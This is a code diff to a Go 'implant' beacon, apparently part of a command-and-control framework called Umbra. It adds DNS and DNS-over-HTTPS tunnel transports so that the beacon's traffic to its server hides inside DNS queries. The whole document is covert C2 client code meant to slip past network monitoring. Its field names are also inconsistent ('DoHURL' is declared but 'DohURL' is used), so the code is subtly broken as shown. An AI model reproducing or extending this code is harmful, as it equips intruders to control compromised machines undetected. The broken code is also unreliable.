@@ -8,6 +8,7 @@ import (
 	"fmt"
 	"math/rand"
 	"net"
+	"net/url"
 	"os"
 	"time"
 
@@ -51,6 +52,18 @@ type Config struct {
 	// who the server is.  The zero value is the plain TCP connection the
 	// implant made before this field existed.
 	TLS TLSOptions
+	// Transport is "tcp" (the default), "dns" (the tunnel over UDP) or
+	// "doh" (the tunnel over HTTPS).  The tunnel transports carry the
+	// same frames; they differ only in the carrying (see doh.go).
+	Transport string
+	// DoHURL is the resolver endpoint of the doh transport, the address
+	// the dns-message posts go to.
+	DoHURL string
+	// DNSResolver is the resolver the dns transport asks, "host:port".
+	DNSResolver string
+	// DNSDomain is the tunnel domain the queries belong to.  Empty means
+	// tunnel.umbra.local.
+	DNSDomain string
 	// Log receives the lines of the implant.  It never gets anything
 	// that the implant would not put on the wire anyway.
 	Log func(format string, args ...any)
@@ -68,8 +81,21 @@ type Beacon struct {
 
 // New builds a beacon and fills in the defaults.
 func New(cfg Config) (*Beacon, error) {
-	if cfg.Server == "" {
-		return nil, errors.New("the beacon needs the address of the server")
+	switch cfg.Transport {
+	case "", "tcp":
+		if cfg.Server == "" {
+			return nil, errors.New("the beacon needs the address of the server")
+		}
+	case "doh":
+		if cfg.DohURL == "" {
+			return nil, errors.New("the doh transport needs the resolver url (UMBRA_DOH_URL)")
+		}
+	case "dns":
+		if cfg.DNSResolver == "" {
+			return nil, errors.New("the dns transport needs a resolver (UMBRA_DNS_RESOLVER)")
+		}
+	default:
+		return nil, fmt.Errorf("unknown transport %q (tcp, dns, doh)", cfg.Transport)
 	}
 	if len(cfg.PSK) == 0 {
 		return nil, errors.New("the beacon needs a pre-shared key")
@@ -437,6 +463,9 @@ func (b *Beacon) platform() map[string]any {
 
 // dial opens the connection to the server.
 func (b *Beacon) dial(ctx context.Context) (net.Conn, error) {
+	if b.cfg.Transport == "doh" || b.cfg.Transport == "dns" {
+		return b.dialTunnel()
+	}
 	dialer := &net.Dialer{Timeout: b.cfg.Timeout}
 	raw, err := dialer.DialContext(ctx, "tcp", b.cfg.Server)
 	if err != nil {
@@ -466,6 +495,40 @@ func (b *Beacon) dial(ctx context.Context) (net.Conn, error) {
 	if err := conn.HandshakeContext(ctx); err != nil {
 		_ = raw.Close()
 		return nil, fmt.Errorf("tls handshake with %s: %w", b.cfg.Server, err)
+	}
+	return conn, nil
+}
+
+// dialTunnel opens a tunnel connection: the frames ride DNS queries
+// instead of a socket, over UDP (`dns`) or over HTTPS (`doh`).  The
+// deadline is the same one a socket connection gets, so a tunnel that
+// never answers fails the cycle the same way a silent socket does.
+func (b *Beacon) dialTunnel() (net.Conn, error) {
+	domain := b.cfg.DNSDomain
+	if domain == "" {
+		domain = "tunnel.umbra.local"
+	}
+	var carrier dnsCarrier
+	if b.cfg.Transport == "doh" {
+		var tlsConf *tls.Config
+		if b.cfg.TLS.Enabled() {
+			u, err := url.Parse(b.cfg.DohURL)
+			if err != nil {
+				return nil, fmt.Errorf("doh url: %w", err)
+			}
+			conf, err := b.cfg.TLS.ClientConfig(u.Hostname())
+			if err != nil {
+				return nil, err
+			}
+			tlsConf = conf
+		}
+		carrier = newHTTPSCarrier(b.cfg.DohURL, b.cfg.Timeout, tlsConf)
+	} else {
+		carrier = udpCarrier{addr: b.cfg.DNSResolver, timeout: b.cfg.Timeout}
+	}
+	conn := newDoHConn(carrier, domain, b.cfg.ID, b.cfg.Timeout)
+	if b.cfg.Timeout > 0 {
+		_ = conn.SetDeadline(time.Now().Add(b.cfg.Timeout))
 	}
 	return conn, nil
 }
